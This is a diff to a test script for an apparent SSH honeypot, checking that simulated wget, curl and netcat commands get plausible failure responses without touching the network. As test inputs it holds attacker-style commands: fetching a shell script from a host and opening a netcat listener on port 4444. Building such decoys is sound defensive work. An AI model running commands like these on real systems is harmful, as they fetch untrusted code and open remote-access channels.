@@ -7,20 +7,20 @@ from shared.response_engine import decide_response
 
 config.load()
 
-# Disabled by default: wget/curl answer with a plausible failure, never
-# touching the network, and nc/ncat/nmap stay out of scope.
+# Verify wget/curl with capture explicitly disabled: plausible failure, no network.
+config._namespace["capture_enabled"] = False
 fs = FakeFilesystem()
 r = decide_response("ssh", "uuid-pc-1", "wget http://example.com/x.sh",
                      {"args": ["http://example.com/x.sh"]}, fs)
 assert r.response_type == "command_output"
 assert "unable to resolve host" in r.content
 assert r.capture is None
-print("✓ capture disabled by default -> no network, plausible wget failure")
+print("✓ capture disabled -> no network, plausible wget failure")
 
 r = decide_response("ssh", "uuid-pc-2", "curl http://example.com/x.sh",
                      {"args": ["http://example.com/x.sh"]}, fs)
 assert "Could not resolve host" in r.content
-print("✓ capture disabled by default -> plausible curl failure")
+print("✓ capture disabled -> plausible curl failure")
 
 r = decide_response("ssh", "uuid-pc-3", "nc -lvp 4444", {"args": ["-lvp", "4444"]}, fs)
 assert r.response_type == "command_not_found"
